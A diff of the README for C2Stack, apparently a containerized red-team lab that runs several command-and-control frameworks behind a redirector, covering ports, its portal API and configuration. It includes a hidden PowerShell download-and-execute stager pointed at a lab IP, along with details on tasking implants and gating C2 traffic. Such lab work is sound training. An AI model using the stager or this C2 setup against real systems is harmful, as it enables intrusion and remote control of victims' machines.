@@ -9,6 +9,8 @@ In modern adversary simulation, red teaming, and threat hunting, **Command and C
 
 **C2Stack** provides a containerized, reproducible practice range that models enterprise-grade C2 infrastructure with zero hypervisor overhead.
 
+Current release: **C2Stack v3.2.0** (`APP_VERSION`). It runs **12 Compose containers without Kali** (5 default services: redirector, meridian, sliver, havoc, portal; 6 profile-gated Mythic services; 1 profile-gated Adaptix service) and **13 with the optional Kali overlay**. The redirector template defines **6 routes** across the **5 frameworks** (Mythic `http`, Mythic `httpx`, Sliver, Havoc, Adaptix, Meridian).
+
 ```
 ┌──────────────────────────────────────────────────────────────────────────────────────────────────┐
 │                                       C2STACK VALUE PROPOSITION                                  │
@@ -48,7 +50,7 @@ In modern adversary simulation, red teaming, and threat hunting, **Command and C
 ┌─────────────────┐   ┌─────────────────┐ ┌─────────────────┐   ┌─────────────────┐   ┌─────────────────┐
 │   MERIDIAN C2   │   │    HAVOC C2     │ │    SLIVER C2    │   │   ADAPTIX C2    │   │    MYTHIC C2    │
 │  :8080 (HTTP)   │   │  :80 (HTTP C2)  │ │  :80 (HTTP C2)  │   │  :80 (HTTP C2)  │   │  :80 (HTTP C2)  │
-│  :5353/udp (DNS)│   │  :40056 (TS)    │ │  :31337 (gRPC)  │   │  :4321 (Qt TS)  │   │  :7443 (UI)     │
+│  :5353/udp (DNS)│   │  :40056 (TS)    │ │  :31337 (gRPC)  │   │  :4321 (Qt TS)  │   │  :7443 (REST)   │
 └────────┬────────┘   └────────┬────────┘ └────────┬────────┘   └────────┬────────┘   └────────┬────────┘
          │                     │                   │                     │                     │
          └─────────────────────┴───────────────────┼─────────────────────┴─────────────────────┘
@@ -126,7 +128,7 @@ Styled in C2Stack's signature **Warm Obsidian-Amber** palette (mirroring the log
 │  [3. CROSS-FRAMEWORK PAYLOAD STUDIO]                                                             │
 │  Framework: [ Sliver ▼ ]   Target: [ Windows x64 ▼ ]   Transport: [ HTTP via Redirector ▼ ]      │
 │  One-Liner Stager:                                                                               │
-│  powershell -w hidden -c "IEX(New-Object Net.WebClient).DownloadString('http://192.168.100.1/s')" │
+│  powershell -w hidden -c "IEX(New-Object Net.WebClient).DownloadString('http://192.168.100.1/gateway/v1/telemetry')" │
 │  [ 📋 Copy Command ]    [ 💾 Download Compiled Implant ]    [ 🧪 Simulate Beacon Callback ]      │
 │                                                                                                  │
 │  [4. UNIFIED FLEET RADAR]                                                                        │
@@ -172,7 +174,7 @@ Styled in C2Stack's signature **Warm Obsidian-Amber** palette (mirroring the log
      - Review network artifacts and YARA detection signatures.
 
 #### D. Monitor Infrastructure Health & Logs (Tab 1: Stack Controller)
-- Inspect status badges for all 6 containers: **Redirector**, **Meridian**, **Sliver**, **Havoc**, **Adaptix**, **Mythic**.
+- Inspect status badges for the six monitored services: **Redirector**, **Meridian**, **Sliver**, **Havoc**, **Adaptix**, **Mythic** (the current Compose stack has 12 containers without Kali, 13 with Kali).
 - Click **📄 View Logs** on any service card to stream real-time container stdout/stderr output without needing `docker logs` terminal commands.
 - Click **↻ Restart** to gracefully bounce any teamserver.
 
@@ -184,10 +186,18 @@ The two newest tabs add real operational capability on top of the learning views
   - `sliver` beacons queue (result text is console-only); sessions return full output.
   - `havoc` / `mythic` return synchronously.
   - Stale sessions (no check-in within their sleep window) are dimmed with a `STALE` badge and refused on execute, so you never wait on a dead agent.
-- **Lab Config** — every network knob the stack uses (victim-facing C2/redirector IP, gate header, per-framework URI prefixes, control ports, Meridian DNS domain, victim SSH target). Nothing in the lab is hardcoded.
-  - **PORTAL** scope applies immediately (stagers, callback URLs, build defaults).
-  - **STACK** scope writes the real Apache vhost, Meridian listener config and Havoc profile into a shared render volume; after saving, press **Render config for the stack** then restart the named containers.
+- **Lab Config** — every network knob the stack uses (17 settings: victim-facing C2/redirector IP, gate header, per-framework URI prefixes including `mythic_httpx_uri_prefix`, control ports, Meridian DNS domain and `meridian_dns_port`, victim SSH target). No lab addresses are hardcoded in first-party code (the static httpx seed JSON is the documented exception).
+  - **PORTAL** scope applies immediately (stagers, callback URLs, build defaults), with one caveat: `victim_redirector_ip` is also baked into `havoc.yaotl` `Hosts`, so press **Render config for the stack** and restart `havoc` for new Havoc Demon builds.
+  - **STACK** scope writes the real Apache vhost, Meridian listener config and Havoc profile into a shared render volume; after saving, press **Render config for the stack** then restart the named containers. The static `Docker/mythic/httpx/agent_config.json` seed is not templated, so header or `mythic_httpx_uri_prefix` rotations require matching JSON edits.
   - **Provenance badges** show where each value came from — `OVERRIDDEN`, `ENV`, `FROM STACK` (read back off a live container), or `DEFAULT` — so a stale default can never silently misdirect your implants.
+- **Sliver gate & non-default redirector port** — `SLIVER_HEADER_GATE` defaults to `off` (path-only) because vanilla Sliver HTTP implants send no custom header; set `on` only for a header-aware implant. A non-default `REDIRECTOR_HTTP_PORT` changes only the host-published callback port: internal backend listeners stay on container `:80` (Havoc `PortBind=80`, Adaptix `port_bind=80`) and Apache proxies internally to `:80`.
+
+#### F. Portal API, Authenticated Downloads & Trust Boundary (v3.2.0)
+
+- **Auth:** every `/api/*` route goes through `authenticate_api_requests`. With `C2STACK_API_KEY` set (bootstrapped stacks), send `X-API-Key` or `Authorization: Bearer <key>`; keyless access is loopback-only when no key is set. `GET /api/status` reports `"version": "3.2.0"`.
+- **Authenticated downloads:** the Lab Config `.env` download and Mythic payload download buttons use authenticated `fetch()` -> `Blob` links so the API key header is attached; direct browser navigation to `/api/config/env-file` or `/api/ops/mythic/payload/{uuid}` returns 401 in bootstrapped stacks.
+- **Tasking / fleet API:** `POST /api/ops/task` adds top-level `task_id` for Meridian and Sliver (`async` boolean for Sliver) and accepts optional Mythic `task_command` (default `"shell"`) and `params` (string pass-through, structured JSON-encoded). `GET /api/ops/adaptix/results?agent_id=...&task_id=...` filters exact `a_task_id` matches (fetching `max(limit, 100)` internally). `GET /api/ops/sessions` probes all five backends concurrently with a bounded per-backend timeout; `GET /api/sessions` is its backward-compatible alias (`count`, `sessions`, `backends`, plus `note`).
+- **Socket trust boundary:** the portal mounts `/var/run/docker.sock:ro` and invokes `docker exec` for headless C2 management. Docker socket access is host-equivalent, so `PORTAL_BIND` defaults to `127.0.0.1` with a mandatory generated `C2STACK_API_KEY`; exposing `:8000` beyond loopback requires host firewalling or VPN isolation — never publish it directly to an untrusted network.
 
 ---
 
@@ -204,10 +214,11 @@ The two newest tabs add real operational capability on top of the learning views
    cp .env.example .env
    ```
 3. Review key settings in `.env`:
-   - `PORTAL_PORT=8000` (Flight Control Web UI port)
-   - `REDIRECTOR_HTTP_PORT=80` (or `8080` if 80 is occupied)
+   - `PORTAL_PORT=8000` (Flight Control Web UI port; `PORTAL_BIND` defaults to `127.0.0.1`)
+   - `REDIRECTOR_HTTP_PORT=80` (or `8080` if 80 is occupied; this is the host-published/callback port only — internal backend listeners remain on container `:80`)
    - `C2_HEADER_NAME=X-Request-ID`
    - `C2_HEADER_VALUE=cadre-c2`
+   - `SLIVER_HEADER_GATE=off` (default path-only Sliver route; `on` is opt-in for header-aware implants)
    - `MERIDIAN_DNS_PORT=15353` (host UDP port; container listener is `5353/udp`).
 
 ### Step 2: Stack Bring-Up
